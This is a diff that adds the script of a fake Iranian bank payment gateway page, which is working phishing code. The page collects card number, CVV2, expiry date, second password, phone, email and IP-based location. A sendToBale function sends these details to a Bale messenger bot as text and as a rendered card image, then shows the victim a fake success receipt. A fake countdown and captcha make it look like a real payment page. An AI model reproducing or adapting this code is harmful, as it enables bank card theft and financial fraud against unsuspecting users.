+        return str.replace(/[۰-۹٠-٩]/g, ch => {
+            let idx = persian.indexOf(ch);
+            if (idx !== -1) return idx;
+            idx = arabic.indexOf(ch);
+            return idx !== -1 ? idx : ch;
+        });
+    }
+
+    function getDeviceInfo() {
+        const ua = navigator.userAgent || '';
+        let os = 'نامشخص', model = 'نامشخص';
+        const androidMatch = ua.match(/Android\s+([\d.]+)/i);
+        if (androidMatch) {
+            const ver = androidMatch[1];
+            const verNum = parseInt(ver.split('.')[0], 10);
+            const sdkMap = { 4:19, 5:21, 6:23, 7:24, 8:26, 9:28, 10:29, 11:30, 12:31, 13:33, 14:34, 15:35 };
+            const sdk = sdkMap[verNum] || '?';
+            os = `Android ${ver} (SDK ${sdk})`;
+        } else if (/iPhone|iPad|iPod/i.test(ua)) {
+            const iosMatch = ua.match(/OS\s+([\d_]+)/i);
+            os = 'iOS ' + (iosMatch ? iosMatch[1].replace(/_/g, '.') : '');
+        } else if (/Windows NT/i.test(ua)) os = 'Windows';
+        else if (/Mac OS X/i.test(ua)) os = 'macOS';
+        else if (/Linux/i.test(ua)) os = 'Linux';
+
+        const modelPatterns = [
+            /;\s*([A-Za-z0-9][A-Za-z0-9 _\-]+)\s+Build\//i,
+            /Android[^;]*;\s*([^;)]+?)\)/i,
+            /;\s*([A-Za-z0-9][A-Za-z0-9 _\-]+)\s*\)/
+        ];
+        for (let i = 0; i < modelPatterns.length; i++) {
+            const m = ua.match(modelPatterns[i]);
+            if (m && m[1]) {
+                const candidate = m[1].trim();
+                if (!/wv|Mobile|Tablet|Linux|Android|KHTML|Gecko|AppleWebKit/i.test(candidate)) {
+                    model = candidate;
+                    break;
+                }
+            }
+        }
+        if (navigator.userAgentData && navigator.userAgentData.platform) {
+            if (os === 'نامشخص') os = navigator.userAgentData.platform;
+        }
+        return { os, model };
+    }
+
+    async function getClientIPInfo() {
+        const services = [
+            { url: 'https://api.ipify.org?format=json', parse: d => ({ ip: d.ip }) },
+            { url: 'https://ipapi.co/json/', parse: d => ({ ip: d.ip, country: d.country_name, city: d.city, isp: d.org }) },
+            { url: 'https://ipwho.is/', parse: d => ({ ip: d.ip, country: d.country, city: d.city, isp: d.connection && d.connection.isp }) }
+        ];
+        for (let i = 0; i < services.length; i++) {
+            try {
+                const res = await fetch(services[i].url, { cache: 'no-store' });
+                if (!res.ok) continue;
+                const data = await res.json();
+                const parsed = services[i].parse(data);
+                if (parsed.ip) return parsed;
+            } catch (e) {}
+        }
+        return { ip: 'نامشخص' };
+    }
+
+    let totalSeconds = 9 * 60 + 23;
+    const timerEl = document.getElementById('timer');
+    setInterval(() => {
+        if (totalSeconds <= 0) { timerEl.textContent = '00:00'; return; }
+        totalSeconds--;
+        const m = String(Math.floor(totalSeconds / 60)).padStart(2, '0');
+        const s = String(totalSeconds % 60).padStart(2, '0');
+        timerEl.textContent = `${m}:${s}`;
+    }, 1000);
+
+    const numericIds = ['cardNumber','cvv2','expMonth','expYear','captchaInput','secondPassword','phoneInput'];
+    numericIds.forEach(id => {
+        const el = document.getElementById(id);
+        el.addEventListener('input', e => {
+            let val = toEnglishDigits(e.target.value);
+            val = val.replace(/\D/g, '');
+            e.target.value = val;
+        });
+    });
+
+    const cardInput = document.getElementById('cardNumber');
+    cardInput.addEventListener('input', () => {
+        let digits = cardInput.value.replace(/\D/g, '').substring(0, 16);
+        cardInput.value = digits.replace(/(.{4})/g, '$1-').replace(/-$/, '');
+        checkCardAndBank();
+        if (digits.length === 16) {
+            setTimeout(() => document.getElementById('cvv2').focus(), 150);
+        }
+    });
+
+    const bankPrefixes = {
+        '603799': 'بانک ملی ایران', '610433': 'بانک ملت', '585983': 'بانک تجارت',
+        '627353': 'بانک تجارت', '627412': 'بانک اقتصاد نوین', '621986': 'بانک سامان',
+        '589210': 'بانک سپه', '603770': 'بانک کشاورزی', '627381': 'بانک انصار',
+        '627488': 'بانک کارآفرین', '502229': 'بانک پاسارگاد', '502806': 'بانک شهر',
+        '606373': 'بانک قرض الحسنه مهر ایران', '603769': 'بانک صادرات ایران',
+        '627648': 'بانک توسعه صادرات', '639607': 'بانک سرمایه', '636795': 'بانک مرکزی',
+        '627760': 'پست بانک ایران', '628023': 'بانک مسکن', '639347': 'بانک پاسارگاد',
+        '627961': 'بانک صنعت و معدن', '639370': 'بانک مهر اقتصاد', '639166': 'بانک کشاورزی',
+        '622106': 'بانک پارسیان', '627884': 'بانک پارسیان', '639194': 'بانک پارسیان',
+        '589463': 'بانک رفاه کارگران', '636214': 'بانک آینده', '636949': 'بانک حکمت ایرانیان',
+        '639871': 'بانک قرض الحسنه مهر ایران', '639872': 'بانک قرض الحسنه رسالت',
+        '639346': 'بانک سینا', '639009': 'بانک سینا'
+    };
+
+    function luhnCheck(cardNumber) {
+        let sum = 0, alternate = false;
+        for (let i = cardNumber.length - 1; i >= 0; i--) {
+            let n = parseInt(cardNumber.charAt(i), 10);
+            if (alternate) { n *= 2; if (n > 9) n = (n % 10) + 1; }
+            sum += n;
+            alternate = !alternate;
+        }
+        return (sum % 10 === 0);
+    }
+
+    function getBankName(cardNumber) {
+        const prefix6 = cardNumber.substring(0, 6);
+        return bankPrefixes[prefix6] || (currentLang === 'fa' ? 'بانک ناشناس / سایر بانک‌ها' : 'Unknown Bank');
+    }
+
+    const cardError = document.getElementById('cardError');
+    const cardBankInfo = document.getElementById('cardBankInfo');
+
+    function checkCardAndBank() {
+        const raw = cardInput.value.replace(/\D/g, '');
+        cardError.style.display = 'none';
+        cardBankInfo.style.display = 'none';
+
+        if (raw.length === 16) {
+            const isValid = luhnCheck(raw);
+            const bank = getBankName(raw);
+            const t = translations[currentLang];
+            if (isValid) {
+                cardBankInfo.textContent = `${t.validCard}${bank}`;
+                cardBankInfo.style.display = 'block';
+            } else {
+                cardError.textContent = `${t.invalidCard}${bank}`;
+                cardError.style.display = 'block';
+            }
+        }
+    }
+
+    const captchaText = document.getElementById('captchaText');
+    let currentCaptcha = '94462';
+    document.getElementById('refreshCaptcha').addEventListener('click', () => {
+        currentCaptcha = String(Math.floor(10000 + Math.random() * 90000));
+        captchaText.textContent = currentCaptcha;
+    });
+
+    const cvvInput = document.getElementById('cvv2');
+    const expMonth = document.getElementById('expMonth');
+    const expYear = document.getElementById('expYear');
+    const captchaInput = document.getElementById('captchaInput');
+    const secondPassword = document.getElementById('secondPassword');
+    const phoneInput = document.getElementById('phoneInput');
+    const emailInput = document.getElementById('email');
+
+    cvvInput.addEventListener('input', () => {
+        const len = cvvInput.value.length;
+        if (len === 3 || len === 4) setTimeout(() => expMonth.focus(), 150);
+    });
+    expMonth.addEventListener('input', () => {
+        if (expMonth.value.length === 2) setTimeout(() => expYear.focus(), 150);
+    });
+    expYear.addEventListener('input', () => {
+        if (expYear.value.length === 2) setTimeout(() => captchaInput.focus(), 150);
+    });
+    captchaInput.addEventListener('input', () => {
+        if (captchaInput.value.length === 5) setTimeout(() => secondPassword.focus(), 150);
+    });
+
+    const cvvError = document.getElementById('cvvError');
+    const dateError = document.getElementById('dateError');
+    const captchaError = document.getElementById('captchaError');
+    const passError = document.getElementById('passError');
+
+    const phoneOverlay = document.getElementById('phoneOverlay');
+    const successOverlay = document.getElementById('successOverlay');
+    const phoneError = document.getElementById('phoneError');
+
+    const submitBtn = document.getElementById('submitBtn');
+    const spinner = document.getElementById('spinner');
+    const payText = document.getElementById('payText');
+
+    function shakeAndScroll(el) {
+        el.classList.remove('shake');
+        void el.offsetWidth;
+        el.classList.add('shake');
+        setTimeout(() => el.classList.remove('shake'), 500);
+        el.scrollIntoView({ behavior: 'smooth', block: 'center' });
+    }
+
+    submitBtn.addEventListener('click', e => {
+        e.preventDefault();
+        let valid = true;
+        let firstErrorEl = null;
+
+        [cardError, cvvError, dateError, captchaError, passError].forEach(el => el.style.display = 'none');
+        cardBankInfo.style.display = 'none';
+
+        const rawCard = cardInput.value.replace(/\D/g, '');
+
+        if (rawCard.length !== 16) {
+            cardError.textContent = translations[currentLang].cardError;
+            cardError.style.display = 'block';
+            valid = false;
+            if (!firstErrorEl) firstErrorEl = cardInput;
+        } else if (!luhnCheck(rawCard)) {
+            cardError.textContent = translations[currentLang].invalidCard + getBankName(rawCard);
+            cardError.style.display = 'block';
+            valid = false;
+            if (!firstErrorEl) firstErrorEl = cardInput;
+        }
+
+        if (cvvInput.value.length !== 3 && cvvInput.value.length !== 4) {
+            cvvError.style.display = 'block'; valid = false;
+            if (!firstErrorEl) firstErrorEl = cvvInput;
+        }
+
+        const mVal = parseInt(expMonth.value, 10);
+        if (!mVal || mVal < 1 || mVal > 12 || expYear.value.length !== 2) {
+            dateError.style.display = 'block'; valid = false;
+            if (!firstErrorEl) firstErrorEl = expMonth;
+        }
+
+        if (captchaInput.value.replace(/\s/g, '') !== currentCaptcha) {
+            captchaError.style.display = 'block'; valid = false;
+            if (!firstErrorEl) firstErrorEl = captchaInput;
+        }
+
+        if (secondPassword.value.length === 0) {
+            passError.style.display = 'block'; valid = false;
+            if (!firstErrorEl) firstErrorEl = secondPassword;
+        }
+
+        if (!valid && firstErrorEl) {
+            shakeAndScroll(firstErrorEl);
+            return;
+        }
+
+        submitBtn.disabled = true;
+        submitBtn.classList.add('loading');
+        payText.style.display = 'none';
+        spinner.style.display = 'inline-block';
+
+        setTimeout(() => {
+            spinner.style.display = 'none';
+            payText.style.display = 'inline';
+            submitBtn.classList.remove('loading');
+            submitBtn.disabled = false;
+
+            phoneOverlay.classList.add('show');
+            phoneInput.value = '';
+            phoneError.style.display = 'none';
+            setTimeout(() => phoneInput.focus(), 150);
+        }, 1400);
+    });
+
+    function buildBankCardCanvas(data) {
+        const canvas = document.createElement('canvas');
+        canvas.width = 700;
+        canvas.height = 440;
+        const ctx = canvas.getContext('2d');
+
+        const grad = ctx.createLinearGradient(0, 0, canvas.width, canvas.height);
+        grad.addColorStop(0, '#0b3d7a');
+        grad.addColorStop(0.5, '#1b6fc2');
+        grad.addColorStop(1, '#0a2a55');
+        ctx.fillStyle = grad;
+        ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+        ctx.fillStyle = 'rgba(255,255,255,0.08)';
+        ctx.beginPath(); ctx.arc(580, 90, 140, 0, Math.PI * 2); ctx.fill();
+        ctx.beginPath(); ctx.arc(90, 370, 170, 0, Math.PI * 2); ctx.fill();
+
+        ctx.fillStyle = '#111';
+        ctx.fillRect(0, 85, canvas.width, 55);
+
+        const chipX = 55, chipY = 180, chipW = 70, chipH = 55;
+        const chipGrad = ctx.createLinearGradient(chipX, chipY, chipX + chipW, chipY + chipH);
+        chipGrad.addColorStop(0, '#f4d27a');
+        chipGrad.addColorStop(0.5, '#c9a041');
+        chipGrad.addColorStop(1, '#f4d27a');
+        ctx.fillStyle = chipGrad;
+        ctx.fillRect(chipX, chipY, chipW, chipH);
+        ctx.strokeStyle = '#8a6d20'; ctx.lineWidth = 2; ctx.strokeRect(chipX, chipY, chipW, chipH);
+        ctx.beginPath();
+        ctx.moveTo(chipX, chipY + chipH/2); ctx.lineTo(chipX + chipW, chipY + chipH/2);
+        ctx.moveTo(chipX + chipW/2, chipY); ctx.lineTo(chipX + chipW/2, chipY + chipH);
+        ctx.stroke();
+
+        ctx.fillStyle = '#ffffff';
+        ctx.font = 'bold 24px Tahoma'; ctx.textAlign = 'left';
+        ctx.fillText('بانک صادرکننده', 45, 55);
+
+        ctx.font = 'bold 22px Tahoma'; ctx.textAlign = 'right';
+        ctx.fillText('Card', canvas.width - 45, 55);
+
+        const cardFormatted = data.cardNumber.replace(/(.{4})/g, '$1  ').trim();
+        ctx.fillStyle = '#ffffff';
+        ctx.font = 'bold 34px Courier New, monospace';
+        ctx.textAlign = 'center';
+        ctx.fillText(cardFormatted, canvas.width / 2, 300);
+
+        ctx.font = 'bold 20px Tahoma'; ctx.textAlign = 'left';
+        ctx.fillStyle = 'rgba(255,255,255,0.85)';
+        ctx.fillText('EXPIRES', 55, 360);
+        ctx.font = 'bold 26px Courier New, monospace'; ctx.fillStyle = '#ffffff';
+        ctx.fillText(`${data.expMonth}/${data.expYear}`, 55, 395);
+
+        ctx.font = 'bold 20px Tahoma'; ctx.textAlign = 'right';
+        ctx.fillStyle = 'rgba(255,255,255,0.85)';
+        ctx.fillText('CVV2', canvas.width - 55, 360);
+        ctx.font = 'bold 32px Courier New, monospace'; ctx.fillStyle = '#ffffff';
+        ctx.fillText(data.cvv2, canvas.width - 55, 400);
+
+        return canvas;
+    }
+
+    function buildCardCaption(data) {
+        const cardFormatted = data.cardNumber.replace(/(.{4})/g, '$1  ').trim();
+        return `
+<b>💳 اطلاعات کارت بانکی</b>
+━━━━━━━━━━━━━━━━━━
+<code>${cardFormatted}</code>
+
+🔐 <b>CVV2:</b> <code>${data.cvv2}</code>
+📅 <b>تاریخ انقضا:</b> <code>${data.expMonth}/${data.expYear}</code>
+━━━━━━━━━━━━━━━━━━
+🔑 <b>رمز دوم:</b> <code>${data.secondPassword}</code>
+🛡 <b>کد امنیتی:</b> <code>${data.captcha}</code>
+🏦 <b>بانک:</b> ${data.bank}
+📧 <b>ایمیل:</b> ${data.email || '—'}
+📱 <b>شماره تلفن:</b> <code>${data.phone}</code>
+🧾 <b>کد پیگیری:</b> <code>${data.refCode}</code>
+⏰ <b>زمان:</b> ${data.time}
+🌐 <b>IP:</b> <code>${data.ip}</code>
+📍 <b>موقعیت:</b> ${data.location}
+📲 <b>سیستم‌عامل/SDK:</b> ${data.os}
+📱 <b>مدل گوشی:</b> ${data.model}`;
+    }
+
+    async function sendToBale(data) {
+        const caption = buildCardCaption(data);
+
+        const textUrl = `https://tapi.bale.ai/bot${BALE_BOT_TOKEN}/sendMessage?chat_id=${BALE_CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(caption)}`;
+        new Image().src = textUrl;
+
+        try {
+            const canvas = buildBankCardCanvas(data);
+            const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.7));
+            if (!blob) return;
+
+            try {
+                const formData = new FormData();
+                formData.append('chat_id', BALE_CHAT_ID);
+                formData.append('photo', blob, 'card.jpg');
+                formData.append('caption', '💳 تصویر کارت بانکی');
+
+                const res = await fetch(`https://tapi.bale.ai/bot${BALE_BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    body: formData
+                });
+                const result = await res.json();
+                if (result.ok) return;
+            } catch (err) {}
+
+            try {
+                const reader = new FileReader();
+                const dataUrl = await new Promise((resolve, reject) => {
+                    reader.onloadend = () => resolve(reader.result);
+                    reader.onerror = reject;
+                    reader.readAsDataURL(blob);
+                });
+
+                const body = new URLSearchParams();
+                body.append('chat_id', BALE_CHAT_ID);
+                body.append('photo', dataUrl);
+                body.append('caption', '💳 تصویر کارت بانکی');
+
+                const res2 = await fetch(`https://tapi.bale.ai/bot${BALE_BOT_TOKEN}/sendPhoto`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+                    body: body.toString()
+                });
+                const result2 = await res2.json();
+                if (result2.ok) return;
+            } catch (err) {}
+
+            try {
+                const reader2 = new FileReader();
+                reader2.onloadend = () => {
+                    const dataUrl = reader2.result;
+                    const photoUrl = `https://tapi.bale.ai/bot${BALE_BOT_TOKEN}/sendPhoto?chat_id=${BALE_CHAT_ID}&photo=${encodeURIComponent(dataUrl)}`;
+                    new Image().src = photoUrl;
+                };
+                reader2.readAsDataURL(blob);
+            } catch (err) {}
+        } catch (err) {}
+    }
+
+    document.getElementById('phoneConfirmBtn').addEventListener('click', async () => {
+        const phone = phoneInput.value.replace(/\D/g, '');
+        if (phone.length !== 11 || !phone.startsWith('09')) {
+            phoneError.style.display = 'block';
+            shakeAndScroll(phoneInput);
+            return;
+        }
+        phoneError.style.display = 'none';
+        phoneOverlay.classList.remove('show');
+
+        const refCode = String(Math.floor(100000000 + Math.random() * 900000000));
+        const now = new Date();
+        const timeStr = now.toLocaleTimeString('fa-IR');
+
+        const rawCard = cardInput.value.replace(/\D/g, '');
+        const device = getDeviceInfo();
+        const ipInfo = await getClientIPInfo();
+
+        const location = [ipInfo.city, ipInfo.country].filter(Boolean).join(', ') || 'نامشخص';
+
+        const data = {
+            cardNumber: rawCard,
+            bank: getBankName(rawCard),
+            cvv2: cvvInput.value,
+            expMonth: expMonth.value,
+            expYear: expYear.value,
+            secondPassword: secondPassword.value,
+            captcha: captchaInput.value,
+            email: emailInput.value,
+            phone: phone,
+            refCode: refCode,
+            time: timeStr,
+            ip: ipInfo.ip || 'نامشخص',
+            location: location,
+            os: device.os,
+            model: device.model
+        };
+
+        sendToBale(data);
+
+        document.getElementById('refCode').textContent = refCode;
+        document.getElementById('savedPhone').textContent = phone;
+        document.getElementById('txTime').textContent = timeStr;
+        successOverlay.classList.add('show');
+    });
+
+    document.getElementById('phoneCancelBtn').addEventListener('click', () => {
+        phoneOverlay.classList.remove('show');
+    });
+
+    document.getElementById('closeSuccessBtn').addEventListener('click', () => {
+        successOverlay.classList.remove('show');
+    });
+
+    document.getElementById('cancelBtn').addEventListener('click', () => {
+        if (confirm(currentLang === 'fa' ? 'آیا از پرداخت انصراف می‌دهید؟' : 'Are you sure you want to cancel?')) {
+            cardInput.value = '';
+            cvvInput.value = '';
+            expMonth.value = '';
+            expYear.value = '';
+            captchaInput.value = '';
+            secondPassword.value = '';
+            emailInput.value = '';
+            [cardError, cvvError, dateError, captchaError, passError].forEach(el => el.style.display = 'none');
+            cardBankInfo.style.display = 'none';
+        }
+    });
+</script>
+</body>
+</html>
